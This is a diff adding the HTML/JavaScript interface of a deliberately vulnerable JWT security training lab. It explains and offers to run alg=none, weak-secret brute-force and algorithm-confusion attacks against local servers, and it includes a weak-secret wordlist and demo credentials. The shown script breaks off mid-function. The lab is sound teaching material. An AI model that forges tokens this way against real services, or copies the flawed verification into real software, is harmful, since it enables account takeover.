@@ -1,0 +1,844 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8"/>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>jwt-security-lab — Karim Deghidy</title>
+  <style>
+    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+    :root {
+      --bg:         #060d18;
+      --surface:    #0b1525;
+      --card:       #0f1e34;
+      --border:     #1a2d47;
+      --border-dim: #111e30;
+      --accent:     #2f7de1;
+      --accent-dim: #1a4a8a;
+      --cyan:       #38bdf8;
+      --green:      #34d399;
+      --red:        #f87171;
+      --red-dark:   #7f1d1d;
+      --yellow:     #fbbf24;
+      --purple:     #a78bfa;
+      --text:       #c8d8ec;
+      --text-dim:   #4e6a8a;
+      --mono:       'Consolas', 'Fira Code', 'Courier New', monospace;
+    }
+
+    body { font-family: 'Segoe UI', system-ui, sans-serif; background: var(--bg); color: var(--text); min-height: 100vh; line-height: 1.5; }
+
+    /* ── Header ── */
+    header {
+      background: linear-gradient(160deg, #091220 0%, #060d18 100%);
+      border-bottom: 1px solid var(--accent-dim);
+      padding: 24px 48px;
+      display: flex; justify-content: space-between; align-items: center; flex-wrap: wrap; gap: 16px;
+    }
+    .header-brand { display: flex; flex-direction: column; gap: 5px; }
+    .header-title { font-size: 1.3rem; font-weight: 700; color: var(--cyan); letter-spacing: 0.5px; }
+    .header-title span { color: var(--text-dim); font-weight: 400; font-size: 0.95rem; }
+    .header-sub { font-size: 0.77rem; color: var(--text-dim); }
+    .header-meta { display: flex; flex-direction: column; align-items: flex-end; gap: 8px; }
+    .badges { display: flex; gap: 8px; }
+    .badge { font-size: 0.62rem; font-weight: 700; padding: 3px 9px; border-radius: 3px; letter-spacing: 1.2px; text-transform: uppercase; }
+    .badge-vuln  { background: #450a0a; color: #fca5a5; border: 1px solid #7f1d1d; }
+    .badge-lab   { background: #0c2340; color: #93c5fd; border: 1px solid #1d4ed8; }
+    .badge-owasp { background: #1a1000; color: #fde68a; border: 1px solid #92400e; }
+    .author-line { font-size: 0.75rem; color: var(--text-dim); }
+    .author-line a { color: var(--accent); text-decoration: none; }
+    .author-line a:hover { color: var(--cyan); }
+
+    /* ── Layout ── */
+    .container { max-width: 1160px; margin: 0 auto; padding: 32px 24px; }
+
+    /* ── Alert ── */
+    .alert { border-radius: 6px; padding: 13px 17px; font-size: 0.82rem; margin-bottom: 26px; line-height: 1.65; display: flex; gap: 12px; align-items: flex-start; }
+    .alert-info { background: #0a1e38; border: 1px solid #1d4ed8; color: #93c5fd; }
+    .alert strong { color: #bfdbfe; }
+
+    /* ── Section titles ── */
+    .section-title { font-size: 0.72rem; font-weight: 700; letter-spacing: 2px; text-transform: uppercase; color: var(--text-dim); margin-bottom: 14px; display: flex; align-items: center; gap: 10px; }
+    .section-title::after { content: ''; flex: 1; height: 1px; background: var(--border-dim); }
+
+    /* ── Grid ── */
+    .grid-2 { display: grid; grid-template-columns: 1fr 1fr; gap: 18px; margin-bottom: 26px; }
+    .grid-3 { display: grid; grid-template-columns: 1fr 1fr 1fr; gap: 14px; }
+
+    /* ── Cards ── */
+    .card { background: var(--card); border: 1px solid var(--border); border-radius: 8px; padding: 20px; }
+    .card-title { font-size: 0.72rem; font-weight: 700; letter-spacing: 1.5px; text-transform: uppercase; color: var(--cyan); margin-bottom: 16px; padding-bottom: 10px; border-bottom: 1px solid var(--border-dim); }
+
+    /* ── Form ── */
+    label { display: block; font-size: 0.74rem; color: var(--text-dim); margin-bottom: 5px; }
+    input, textarea {
+      width: 100%; background: var(--bg); border: 1px solid var(--border); border-radius: 5px;
+      padding: 9px 12px; color: var(--text); font-size: 0.87rem; margin-bottom: 13px;
+      outline: none; transition: border-color 0.15s; font-family: inherit;
+    }
+    input:focus, textarea:focus { border-color: var(--accent); }
+    textarea { resize: vertical; min-height: 72px; }
+
+    /* ── Buttons ── */
+    button { width: 100%; border: none; border-radius: 5px; padding: 10px 14px; font-size: 0.85rem; font-weight: 600; cursor: pointer; transition: filter 0.15s, transform 0.1s; letter-spacing: 0.2px; }
+    button:active { transform: scale(0.98); }
+    button:hover  { filter: brightness(1.12); }
+    .btn-primary { background: var(--accent); color: #fff; }
+    .btn-success { background: #16803d; color: #fff; }
+    .btn-danger  { background: #b91c1c; color: #fff; }
+    .btn-purple  { background: #6d28d9; color: #fff; }
+    .btn-sm      { padding: 8px 12px; font-size: 0.81rem; }
+    .btn-row     { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
+
+    /* ── Terminal ── */
+    .terminal {
+      background: #03080f; border: 1px solid var(--border-dim); border-radius: 6px;
+      padding: 13px 15px; min-height: 100px; font-family: var(--mono); font-size: 0.77rem;
+      color: var(--green); white-space: pre-wrap; word-break: break-all; margin-top: 13px; line-height: 1.6;
+    }
+    .terminal.red    { color: var(--red); }
+    .terminal.yellow { color: var(--yellow); }
+
+    /* ── Token display ── */
+    .token-box {
+      background: #03080f; border: 1px solid var(--accent-dim); border-radius: 5px;
+      padding: 10px 12px; font-family: var(--mono); font-size: 0.73rem; color: var(--yellow);
+      word-break: break-all; margin: 10px 0 13px; line-height: 1.5;
+    }
+
+    /* ── JWT Inspector ── */
+    .jwt-parts { display: grid; grid-template-columns: 1fr 1fr 1fr; gap: 10px; margin-top: 14px; }
+    .jwt-part { border-radius: 6px; padding: 12px; }
+    .jwt-part-header  { background: #1a0d2e; border: 1px solid #5b21b6; }
+    .jwt-part-payload { background: #0d1f0d; border: 1px solid #166534; }
+    .jwt-part-sig     { background: #1a0a0a; border: 1px solid #7f1d1d; }
+    .jwt-part-label   { font-size: 0.62rem; font-weight: 700; letter-spacing: 1.4px; text-transform: uppercase; margin-bottom: 8px; }
+    .jwt-part-header  .jwt-part-label { color: #a78bfa; }
+    .jwt-part-payload .jwt-part-label { color: #4ade80; }
+    .jwt-part-sig     .jwt-part-label { color: #f87171; }
+    .jwt-part-content { font-family: var(--mono); font-size: 0.73rem; white-space: pre-wrap; word-break: break-all; line-height: 1.55; }
+    .jwt-part-header  .jwt-part-content { color: #c4b5fd; }
+    .jwt-part-payload .jwt-part-content { color: #86efac; }
+    .jwt-part-sig     .jwt-part-content { color: #fca5a5; }
+
+    .claim-row { display: flex; justify-content: space-between; align-items: flex-start; gap: 10px; padding: 5px 0; border-bottom: 1px solid var(--border-dim); font-size: 0.78rem; }
+    .claim-row:last-child { border-bottom: none; }
+    .claim-key   { color: var(--cyan); font-family: var(--mono); min-width: 60px; }
+    .claim-val   { color: var(--text); text-align: right; word-break: break-all; }
+    .claim-badge { font-size: 0.6rem; font-weight: 700; padding: 1px 6px; border-radius: 3px; letter-spacing: 0.8px; text-transform: uppercase; margin-top: 2px; display: inline-block; }
+    .cb-exp  { background: #14532d; color: #4ade80; border: 1px solid #166534; }
+    .cb-iat  { background: #1e1a00; color: #fbbf24; border: 1px solid #92400e; }
+    .cb-warn { background: #450a0a; color: #fca5a5; border: 1px solid #7f1d1d; }
+    .cb-ok   { background: #0c2340; color: #93c5fd; border: 1px solid #1d4ed8; }
+
+    /* ── Comparison panel ── */
+    .comparison-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 18px; margin-top: 14px; }
+    .comp-panel { border-radius: 7px; padding: 16px; }
+    .comp-vuln  { background: #150505; border: 1px solid #7f1d1d; }
+    .comp-secure{ background: #041208; border: 1px solid #166534; }
+    .comp-label { font-size: 0.68rem; font-weight: 700; letter-spacing: 1.5px; text-transform: uppercase; margin-bottom: 10px; padding-bottom: 8px; border-bottom: 1px solid var(--border-dim); }
+    .comp-vuln   .comp-label { color: var(--red); }
+    .comp-secure .comp-label { color: var(--green); }
+    .comp-terminal { background: #020609; border-radius: 5px; padding: 11px 13px; font-family: var(--mono); font-size: 0.75rem; white-space: pre-wrap; word-break: break-all; line-height: 1.6; min-height: 90px; margin-top: 10px; }
+    .comp-vuln   .comp-terminal { color: var(--red); border: 1px solid #450a0a; }
+    .comp-secure .comp-terminal { color: var(--green); border: 1px solid #14532d; }
+
+    /* ── Attack cards ── */
+    .attack-grid { display: flex; flex-direction: column; gap: 16px; }
+    .attack-card { background: var(--card); border: 1px solid var(--red-dark); border-radius: 8px; padding: 20px; }
+    .attack-header { display: flex; align-items: baseline; gap: 12px; margin-bottom: 10px; }
+    .attack-id { font-size: 0.63rem; font-weight: 700; padding: 2px 7px; border-radius: 3px; letter-spacing: 1px; background: #450a0a; color: #fca5a5; border: 1px solid #7f1d1d; white-space: nowrap; }
+    .attack-title { font-size: 0.93rem; font-weight: 600; color: var(--red); }
+    .attack-meta { font-size: 0.71rem; color: var(--text-dim); margin-bottom: 11px; font-family: var(--mono); }
+    .attack-desc { font-size: 0.83rem; color: #8ca8c8; line-height: 1.7; margin-bottom: 15px; }
+    .attack-desc code { background: #0a1525; border: 1px solid var(--border-dim); border-radius: 3px; padding: 1px 5px; font-family: var(--mono); font-size: 0.77rem; color: var(--cyan); }
+    .attack-desc em { color: var(--yellow); font-style: normal; font-weight: 500; }
+
+    /* ── Vuln table ── */
+    .vuln-table { width: 100%; border-collapse: collapse; font-size: 0.79rem; margin-bottom: 22px; }
+    .vuln-table th { text-align: left; padding: 8px 12px; color: var(--text-dim); font-weight: 600; font-size: 0.69rem; letter-spacing: 0.8px; text-transform: uppercase; border-bottom: 1px solid var(--border); }
+    .vuln-table td { padding: 9px 12px; border-bottom: 1px solid var(--border-dim); color: var(--text); }
+    .vuln-table tr:last-child td { border-bottom: none; }
+    .vuln-table td:first-child { font-family: var(--mono); color: var(--yellow); font-size: 0.74rem; }
+    .sev-crit { display: inline-block; background: #450a0a; color: #fca5a5; font-size: 0.63rem; font-weight: 700; padding: 2px 7px; border-radius: 3px; letter-spacing: 0.8px; text-transform: uppercase; }
+
+    /* ── Divider ── */
+    .divider { border: none; border-top: 1px solid var(--border-dim); margin: 28px 0; }
+
+    /* ── Status dot ── */
+    .status-dot { width: 8px; height: 8px; border-radius: 50%; display: inline-block; margin-right: 6px; }
+    .dot-green { background: var(--green); box-shadow: 0 0 6px var(--green); }
+    .dot-red   { background: var(--red);   box-shadow: 0 0 6px var(--red); }
+    .dot-gray  { background: var(--text-dim); }
+
+    /* ── Tab system ── */
+    .tab-row { display: flex; gap: 4px; margin-bottom: -1px; }
+    .tab-btn { width: auto; padding: 7px 16px; border-radius: 5px 5px 0 0; font-size: 0.77rem; font-weight: 600; border: 1px solid var(--border); border-bottom: none; background: var(--bg); color: var(--text-dim); cursor: pointer; letter-spacing: 0.3px; transition: background 0.15s, color 0.15s; }
+    .tab-btn.active { background: var(--card); color: var(--cyan); border-color: var(--border); }
+    .tab-panel { display: none; }
+    .tab-panel.active { display: block; }
+  </style>
+</head>
+<body>
+
+<!-- ══ Header ══════════════════════════════════════════════════ -->
+<header>
+  <div class="header-brand">
+    <div class="header-title">jwt-security-lab <span>/ attack surface</span></div>
+    <div class="header-sub">JWT vulnerability research environment — Karim Deghidy</div>
+  </div>
+  <div class="header-meta">
+    <div class="badges">
+      <span class="badge badge-vuln">Vulnerable</span>
+      <span class="badge badge-lab">Lab Only</span>
+      <span class="badge badge-owasp">OWASP API2</span>
+    </div>
+    <div class="author-line">
+      <a href="https://www.linkedin.com/in/karim-deghidy-b80b21252" target="_blank">LinkedIn</a> &nbsp;·&nbsp;
+      <a href="https://github.com/Karim-Deghidy/JWT-Security-Lab" target="_blank">GitHub</a> &nbsp;·&nbsp;
+      <a href="https://app.hackthebox.com" target="_blank">Hack The Box</a> &nbsp;·&nbsp; WPT · CCNA
+    </div>
+  </div>
+</header>
+
+<!-- ══ Container ════════════════════════════════════════════════ -->
+<div class="container">
+
+  <!-- Scope notice -->
+  <div class="alert alert-info">
+    <span style="flex-shrink:0;margin-top:1px">⚠</span>
+    <span>
+      This environment exposes a <strong>deliberately misconfigured JWT implementation</strong>
+      reproducing three critical vulnerability classes mapped to
+      <strong>OWASP API Security Top 10 — API2:2023 Broken Authentication</strong>.
+      All exploits target the local server only. Use the panels below to interact with each
+      vulnerability, or run the exploit scripts from the <code style="color:#7dd3fc;background:#0a1525;padding:1px 5px;border-radius:3px;font-size:0.78rem">attacks/</code> directory.
+    </span>
+  </div>
+
+  <!-- Vulnerability table -->
+  <div class="section-title">Vulnerability Coverage</div>
+  <table class="vuln-table">
+    <thead><tr><th>ID</th><th>Class</th><th>Severity</th><th>CWE</th><th>Impact</th></tr></thead>
+    <tbody>
+      <tr><td>VULN-01</td><td>Algorithm Confusion (RS256 → HS256)</td><td><span class="sev-crit">Critical</span></td><td>CWE-327</td><td>Token forgery via public key as HMAC secret</td></tr>
+      <tr><td>VULN-02</td><td>None Algorithm Bypass</td><td><span class="sev-crit">Critical</span></td><td>CWE-347</td><td>Signature verification eliminated entirely</td></tr>
+      <tr><td>VULN-03</td><td>Weak HMAC Secret / Brute-Force</td><td><span class="sev-crit">Critical</span></td><td>CWE-916</td><td>Full signing authority via offline key recovery</td></tr>
+    </tbody>
+  </table>
+
+  <!-- ═══════════════════════════════════════════════════════════
+       AUTH + PROBE
+  ════════════════════════════════════════════════════════════ -->
+  <div class="section-title">Authentication & Endpoint Probing</div>
+  <div class="grid-2">
+    <div class="card">
+      <div class="card-title">01 — Authenticate / Obtain Token</div>
+      <label>Username</label>
+      <input id="username" type="text" value="karim"/>
+      <label>Password</label>
+      <input id="password" type="password" value="password1"/>
+      <button class="btn-primary" onclick="login()">Authenticate → Issue JWT</button>
+      <div id="token-area" style="display:none;margin-top:13px">
+        <label>Issued Token (JWT)</label>
+        <div class="token-box" id="token-display"></div>
+      </div>
+      <div class="terminal" id="login-response">// Awaiting authentication request...</div>
+    </div>
+
+    <div class="card">
+      <div class="card-title">02 — Probe Protected Endpoints</div>
+      <label>Bearer Token (auto-populated on login)</label>
+      <input id="token-input" placeholder="Paste token or authenticate first"/>
+      <div class="btn-row" style="margin-bottom:10px">
+        <button class="btn-success btn-sm" onclick="hitDashboard()">GET /dashboard</button>
+        <button class="btn-danger  btn-sm" onclick="hitAdmin()">GET /admin</button>
+      </div>
+      <div class="terminal" id="route-response">// Submit a token to probe endpoint access control...</div>
+    </div>
+  </div>
+
+  <hr class="divider"/>
+
+  <!-- ═══════════════════════════════════════════════════════════
+       JWT INSPECTOR
+  ════════════════════════════════════════════════════════════ -->
+  <div class="section-title">JWT Token Inspector</div>
+  <div class="card">
+    <div class="card-title">03 — Decode & Analyse Token Structure</div>
+    <label>Raw JWT (paste any token to inspect)</label>
+    <textarea id="inspector-input" placeholder="eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiLi4uIn0.signature" style="margin-bottom:10px" oninput="liveInspect()"></textarea>
+    <div style="display:flex;gap:10px;margin-bottom:4px">
+      <button class="btn-purple" style="flex:1" onclick="inspectToken()">Inspect Token</button>
+      <button class="btn-primary" style="flex:1" onclick="useCurrentToken()">↑ Load Current Token</button>
+    </div>
+
+    <div id="inspector-output" style="display:none;margin-top:18px">
+      <!-- Structure: 3 colour-coded segments -->
+      <div style="font-size:0.71rem;color:var(--text-dim);margin-bottom:8px;letter-spacing:0.5px">TOKEN SEGMENTS</div>
+      <div class="jwt-parts">
+        <div class="jwt-part jwt-part-header">
+          <div class="jwt-part-label">Header (JOSE)</div>
+          <div class="jwt-part-content" id="insp-header"></div>
+        </div>
+        <div class="jwt-part jwt-part-payload">
+          <div class="jwt-part-label">Payload (Claims)</div>
+          <div class="jwt-part-content" id="insp-payload"></div>
+        </div>
+        <div class="jwt-part jwt-part-sig">
+          <div class="jwt-part-label">Signature</div>
+          <div class="jwt-part-content" id="insp-sig"></div>
+        </div>
+      </div>
+
+      <!-- Claim analysis -->
+      <div style="margin-top:18px;display:grid;grid-template-columns:1fr 1fr;gap:14px">
+        <div>
+          <div style="font-size:0.71rem;color:var(--text-dim);margin-bottom:8px;letter-spacing:0.5px">CLAIM ANALYSIS</div>
+          <div id="insp-claims"></div>
+        </div>
+        <div>
+          <div style="font-size:0.71rem;color:var(--text-dim);margin-bottom:8px;letter-spacing:0.5px">SECURITY FINDINGS</div>
+          <div id="insp-findings" style="font-size:0.79rem;line-height:1.7"></div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <hr class="divider"/>
+
+  <!-- ═══════════════════════════════════════════════════════════
+       VULNERABLE vs SECURE COMPARISON
+  ════════════════════════════════════════════════════════════ -->
+  <div class="section-title">Vulnerable vs Hardened — Side-by-Side Comparison</div>
+  <div class="card">
+    <div class="card-title">04 — Attack Impact on Both Servers</div>
+    <div style="font-size:0.82rem;color:#8ca8c8;margin-bottom:14px;line-height:1.6">
+      Send the same forged token to both the vulnerable server <span style="color:var(--red);font-family:var(--mono);font-size:0.78rem">:5000</span> and the
+      hardened reference server <span style="color:var(--green);font-family:var(--mono);font-size:0.78rem">:5001</span> simultaneously.
+      The hardened server enforces a server-side algorithm whitelist, a cryptographically random secret,
+      and mandatory claim validation — all three exploits are structurally blocked.
+      Run <span style="color:var(--cyan);font-family:var(--mono);font-size:0.78rem">python secure_app.py</span> in a second terminal for :5001.
+    </div>
+
+    <!-- Attack selector tabs -->
+    <div class="tab-row">
+      <button class="tab-btn active" onclick="switchTab('none')"   id="tab-none">VULN-02 — None Bypass</button>
+      <button class="tab-btn"        onclick="switchTab('brute')"  id="tab-brute">VULN-03 — Brute-Force</button>
+      <button class="tab-btn"        onclick="switchTab('alg')"    id="tab-alg">VULN-01 — Alg Confusion</button>
+    </div>
+
+    <div style="border:1px solid var(--border);border-radius:0 8px 8px 8px;padding:16px;margin-bottom:14px">
+      <!-- None bypass tab -->
+      <div class="tab-panel active" id="panel-none">
+        <div style="font-size:0.79rem;color:#8ca8c8;margin-bottom:12px">
+          Forged token with <code style="color:var(--cyan);background:#0a1525;padding:1px 5px;border-radius:3px;font-size:0.76rem">alg=none</code>,
+          empty signature, <code style="color:var(--yellow);background:#0a1525;padding:1px 5px;border-radius:3px;font-size:0.76rem">role=admin</code> payload.
+          Vulnerable server reads algorithm from token header and skips verification.
+        </div>
+        <button class="btn-danger" onclick="compareAttack('none')">Run Comparison — None Bypass</button>
+      </div>
+      <!-- Brute force tab -->
+      <div class="tab-panel" id="panel-brute">
+        <div style="font-size:0.79rem;color:#8ca8c8;margin-bottom:12px">
+          Token forged with recovered secret <code style="color:var(--yellow);background:#0a1525;padding:1px 5px;border-radius:3px;font-size:0.76rem">'secret123'</code>
+          and <code style="color:var(--yellow);background:#0a1525;padding:1px 5px;border-radius:3px;font-size:0.76rem">role=admin</code>.
+          Hardened server uses a cryptographically random 256-bit key — the recovered secret is invalid.
+        </div>
+        <button class="btn-danger" onclick="compareAttack('brute')">Run Comparison — Brute-Force Token</button>
+      </div>
+      <!-- Alg confusion tab -->
+      <div class="tab-panel" id="panel-alg">
+        <div style="font-size:0.79rem;color:#8ca8c8;margin-bottom:12px">
+          HS256 token forged to simulate algorithm confusion. Hardened server enforces
+          <code style="color:var(--cyan);background:#0a1525;padding:1px 5px;border-radius:3px;font-size:0.76rem">algorithms=['HS256']</code>
+          whitelist — algorithm downgrade is structurally blocked regardless of token header.
+        </div>
+        <button class="btn-danger" onclick="compareAttack('alg')">Run Comparison — Algorithm Confusion</button>
+      </div>
+    </div>
+
+    <div class="comparison-grid">
+      <div class="comp-panel comp-vuln">
+        <div class="comp-label">
+          <span class="status-dot dot-gray" id="dot-vuln"></span>
+          Vulnerable Server — :5000
+        </div>
+        <div class="comp-terminal" id="comp-vuln-out">// Awaiting comparison run...</div>
+      </div>
+      <div class="comp-panel comp-secure">
+        <div class="comp-label">
+          <span class="status-dot dot-gray" id="dot-secure"></span>
+          Hardened Server — :5001
+        </div>
+        <div class="comp-terminal" id="comp-secure-out">// Awaiting comparison run...</div>
+      </div>
+    </div>
+  </div>
+
+  <hr class="divider"/>
+
+  <!-- ═══════════════════════════════════════════════════════════
+       EXPLOIT DEMONSTRATIONS
+  ════════════════════════════════════════════════════════════ -->
+  <div class="section-title">Exploit Demonstrations</div>
+  <div class="attack-grid">
+
+    <!-- VULN-02 -->
+    <div class="attack-card">
+      <div class="attack-header">
+        <span class="attack-id">VULN-02</span>
+        <span class="attack-title">None Algorithm Bypass</span>
+      </div>
+      <div class="attack-meta">CWE-347 · Improper Verification of Cryptographic Signature · /admin → 200</div>
+      <div class="attack-desc">
+        The vulnerable decoder reads the <code>alg</code> claim from the JOSE header — a region of the token
+        controlled by the presenter — before performing any integrity check.
+        Setting <code>alg=none</code> and truncating the signature segment to an empty string causes the
+        decoder to skip signature verification entirely.
+        The forged payload (<em>role=admin</em>) is accepted with zero cryptographic material.
+        Mitigated by enforcing a server-side algorithm whitelist that structurally excludes <code>none</code>.
+      </div>
+      <button class="btn-danger" onclick="noneBypass()">Execute VULN-02 — None Bypass</button>
+      <div class="terminal" id="attack1-response">// Awaiting exploit execution...</div>
+    </div>
+
+    <!-- VULN-03 -->
+    <div class="attack-card">
+      <div class="attack-header">
+        <span class="attack-id">VULN-03</span>
+        <span class="attack-title">Weak HMAC Secret — Offline Brute-Force</span>
+      </div>
+      <div class="attack-meta">CWE-916 · Insufficient Key Strength · /admin → 200 via forged token</div>
+      <div class="attack-desc">
+        HS256 is a symmetric scheme: the same secret material signs and verifies.
+        An intercepted token exposes the signature to offline analysis — each candidate from a wordlist
+        is tested by recomputing the HMAC and comparing it to the token's signature segment,
+        with no server interaction required.
+        Recovery of the secret grants <em>full signing authority</em>: arbitrary users, roles,
+        and expiry windows can be asserted in a new token the server accepts as legitimate.
+        In production attacks, hashcat (mode 16500) tests billions of candidates per second via GPU acceleration.
+      </div>
+      <button class="btn-danger" onclick="bruteForce()">Execute VULN-03 — Brute-Force</button>
+      <div class="terminal" id="attack2-response">// Awaiting exploit execution...</div>
+    </div>
+
+    <!-- VULN-01 -->
+    <div class="attack-card">
+      <div class="attack-header">
+        <span class="attack-id">VULN-01</span>
+        <span class="attack-title">Algorithm Confusion — RS256 → HS256</span>
+      </div>
+      <div class="attack-meta">CWE-327 · Broken Cryptographic Algorithm · Full self-contained simulation</div>
+      <div class="attack-desc">
+        RSA-based JWT schemes use asymmetric key material: a private key signs, the public key verifies.
+        The public key is, by design, freely distributed — discoverable via JWKS endpoints,
+        API documentation, or TLS certificate inspection.
+        A decoder that reads the <code>alg</code> field from the attacker-controlled header
+        can be forced into symmetric (HS256) verification mode.
+        The attacker signs a forged token using the <em>public key as the HMAC secret</em>;
+        the vulnerable decoder — now in HS256 mode — verifies it against the same bytes and grants access.
+        For the full cryptographic simulation, run <code>attacks/alg_confusion.py</code>.
+      </div>
+      <button class="btn-danger" onclick="algConfusion()">Execute VULN-01 — Algorithm Confusion</button>
+      <div class="terminal" id="attack3-response">// Awaiting exploit execution...</div>
+    </div>
+
+  </div>
+</div>
+
+<!-- ══ Script ════════════════════════════════════════════════════ -->
+<script>
+"use strict";
+
+let currentToken = "";
+const API_VULN   = "http://127.0.0.1:5000";
+const API_SECURE = "http://127.0.0.1:5001";
+
+const WORDLIST = [
+  "secret","password","123456","jwt_secret","mysecret",
+  "supersecret","token","key","private","jwt",
+  "secret123","password123","admin","qwerty","letmein"
+];
+
+// ── Helpers ──────────────────────────────────────────────────────
+
+async function apiFetch(base, endpoint, opts = {}) {
+  const r = await fetch(base + endpoint, opts);
+  return { status: r.status, data: await r.json() };
+}
+
+function fmt(obj) { return JSON.stringify(obj, null, 2); }
+function delay(ms) { return new Promise(r => setTimeout(r, ms)); }
+
+function b64urlEncode(obj) {
+  return btoa(JSON.stringify(obj)).replace(/\+/g,"-").replace(/\//g,"_").replace(/=+$/,"");
+}
+function b64urlDecode(str) {
+  str = str.replace(/-/g,"+").replace(/_/g,"/");
+  while (str.length % 4) str += "=";
+  return JSON.parse(atob(str));
+}
+
+// ── Auth ──────────────────────────────────────────────────────────
+
+async function login() {
+  const u   = document.getElementById("username").value.trim();
+  const p   = document.getElementById("password").value;
+  const box = document.getElementById("login-response");
+  box.textContent = "// Dispatching authentication request...\n";
+  try {
+    const { status, data } = await apiFetch(API_VULN, "/login", {
+      method: "POST", headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ username: u, password: p }),
+    });
+    if (data.token) {
+      currentToken = data.token;
+      document.getElementById("token-input").value = currentToken;
+      document.getElementById("token-display").textContent = currentToken;
+      document.getElementById("token-area").style.display = "block";
+      // Auto-populate inspector
+      document.getElementById("inspector-input").value = currentToken;
+      box.textContent = `// HTTP ${status} — ${data.message}\n// Token issued — HS256, secret: [VULN-03: guessable]\n\n${fmt(data)}`;
+    } else {
+      box.textContent = `// HTTP ${status} — Authentication rejected\n\n${fmt(data)}`;
+    }
+  } catch(e) {
+    box.textContent = `// Connection refused — is app.py running on :5000?\n// ${e.message}`;
+  }
+}
+
+// ── Endpoint Probing ─────────────────────────────────────────────
+
+async function hitDashboard() {
+  const token = document.getElementById("token-input").value.trim() || currentToken;
+  const box   = document.getElementById("route-response");
+  if (!token) { box.textContent = "// No token — authenticate first."; return; }
+  try {
+    const { status, data } = await apiFetch(API_VULN, "/dashboard", { headers: { Authorization: `Bearer ${token}` } });
+    box.textContent = `// GET /dashboard  →  HTTP ${status}\n\n${fmt(data)}`;
+  } catch(e) { box.textContent = `// Connection refused — is app.py running?\n// ${e.message}`; }
+}
+
+async function hitAdmin() {
+  const token = document.getElementById("token-input").value.trim() || currentToken;
+  const box   = document.getElementById("route-response");
+  if (!token) { box.textContent = "// No token — authenticate first."; return; }
+  try {
+    const { status, data } = await apiFetch(API_VULN, "/admin", { headers: { Authorization: `Bearer ${token}` } });
+    box.textContent = `// GET /admin  →  HTTP ${status}\n\n${fmt(data)}`;
+  } catch(e) { box.textContent = `// Connection refused — is app.py running?\n// ${e.message}`; }
+}
+
+// ── JWT Inspector ─────────────────────────────────────────────────
+
+function useCurrentToken() {
+  if (!currentToken) { alert("Authenticate first to obtain a token."); return; }
+  document.getElementById("inspector-input").value = currentToken;
+  inspectToken();
+}
+
+function liveInspect() {
+  const val = document.getElementById("inspector-input").value.trim();
+  if (val.split(".").length === 3 && val.length > 20) inspectToken();
+}
+
+function inspectToken() {
+  const raw = document.getElementById("inspector-input").value.trim();
+  const out = document.getElementById("inspector-output");
+
+  if (!raw) { out.style.display = "none"; return; }
+
+  const parts = raw.split(".");
+  if (parts.length !== 3) { out.style.display = "none"; return; }
+
+  let header, payload;
+  try {
+    header  = b64urlDecode(parts[0]);
+    payload = b64urlDecode(parts[1]);
+  } catch(e) { out.style.display = "none"; return; }
+
+  out.style.display = "block";
+
+  // Segments
+  document.getElementById("insp-header").textContent  = JSON.stringify(header,  null, 2);
+  document.getElementById("insp-payload").textContent = JSON.stringify(payload, null, 2);
+  document.getElementById("insp-sig").textContent     = parts[2] === ""
+    ? "(empty — no signature present)"
+    : parts[2].slice(0, 40) + "...\n\n[Base64url-encoded HMAC/RSA signature]";
+
+  // Claim analysis
+  const claimsEl = document.getElementById("insp-claims");
+  claimsEl.innerHTML = "";
+  const now = Math.floor(Date.now() / 1000);
+
+  const claimMeta = {
+    sub: "Subject identifier",
+    iss: "Issuer",
+    aud: "Audience",
+    exp: "Expiry timestamp",
+    iat: "Issued-at timestamp",
+    nbf: "Not-before timestamp",
+    jti: "JWT ID (nonce)",
+    user: "Custom — username",
+    role: "Custom — privilege level",
+  };
+
+  for (const [k, v] of Object.entries(payload)) {
+    const row = document.createElement("div");
+    row.className = "claim-row";
+    let badgeHtml = "";
+    if (k === "exp") {
+      const expired = v < now;
+      const diff = Math.abs(v - now);
+      const h = Math.floor(diff / 3600);
+      const m = Math.floor((diff % 3600) / 60);
+      badgeHtml = expired
+        ? `<span class="claim-badge cb-warn">EXPIRED ${h}h ${m}m ago</span>`
+        : `<span class="claim-badge cb-exp">valid · ${h}h ${m}m left</span>`;
+    } else if (k === "iat") {
+      const d = new Date(v * 1000).toISOString().replace("T", " ").slice(0, 19) + " UTC";
+      badgeHtml = `<span class="claim-badge cb-iat">issued ${d}</span>`;
+    } else if (k === "role" && v === "admin") {
+      badgeHtml = `<span class="claim-badge cb-warn">HIGH PRIVILEGE</span>`;
+    } else if (k === "role") {
+      badgeHtml = `<span class="claim-badge cb-ok">${v}</span>`;
+    }
+    const tooltip = claimMeta[k] || "Custom claim";
+    row.innerHTML = `<span class="claim-key" title="${tooltip}">${k}</span><span class="claim-val">${typeof v === "number" && (k==="exp"||k==="iat"||k==="nbf") ? new Date(v*1000).toISOString().slice(0,19)+"Z" : String(v)}<br>${badgeHtml}</span>`;
+    claimsEl.appendChild(row);
+  }
+
+  // Security findings
+  const findings = document.getElementById("insp-findings");
+  const fs = [];
+  const alg = header.alg || "";
+
+  if (alg.toLowerCase() === "none")
+    fs.push(`<span style="color:var(--red)">⚠ CRITICAL: alg=none — signature is not verified. Token forged with zero key material.</span>`);
+  else if (alg === "HS256")
+    fs.push(`<span style="color:var(--yellow)">⚑ alg=HS256 — symmetric; same key signs & verifies. Weak secret enables offline brute-force (VULN-03).</span>`);
+  else if (alg === "RS256")
+    fs.push(`<span style="color:var(--green)">✓ alg=RS256 — asymmetric; private key required to sign.</span>`);
+  else
+    fs.push(`<span style="color:var(--yellow)">⚑ Unknown algorithm: ${alg}</span>`);
+
+  if (!payload.exp)
+    fs.push(`<span style="color:var(--red)">⚠ No expiry (exp) claim — token never expires.</span>`);
+  else if (payload.exp < now)
+    fs.push(`<span style="color:var(--red)">⚠ Token has expired.</span>`);
+
+  if (!payload.iat)
+    fs.push(`<span style="color:var(--yellow)">⚑ No issued-at (iat) claim — replay window cannot be determined.</span>`);
+
+  if (payload.role === "admin")
+    fs.push(`<span style="color:var(--yellow)">⚑ Elevated role claim (role=admin) — verify this was legitimately issued.</span>`);
+
+  if (parts[2] === "")
